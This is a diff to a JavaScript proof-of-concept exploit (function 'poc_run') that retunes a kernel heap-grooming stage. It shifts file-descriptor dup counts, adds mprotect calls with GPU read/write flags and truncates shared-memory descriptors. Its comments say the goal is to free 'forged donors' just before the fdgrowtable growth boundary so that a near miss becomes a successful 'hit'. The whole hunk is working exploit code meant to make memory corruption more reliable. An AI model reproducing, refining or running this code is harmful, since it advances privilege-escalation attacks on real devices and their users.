@@ -715,14 +715,18 @@ function poc_run() {
   if (R === 9) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 82), tag: 'd9a' });
+    // Donor-freshness fix (GrumpyImpala): free the forged donors just BEFORE the 5120->10240
+    // fdgrowtable boundary, not ~1025 dups early. Net-zero: d9a+d9b still = 680, so lastDup
+    // and every downstream round are identical; only the free timing moves (staleness 1025->~447).
+    // This makes the growth land on FRESH donor pages (p24 falls to 0-6) -> ready=1 converts to hit.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 660), tag: 'd9a' });
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW'));
     calls.push(p756S(74, [P756_P, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW'));
     calls.push(p756S(480, [q.shmFd, 0], 'trunc0'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 20), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
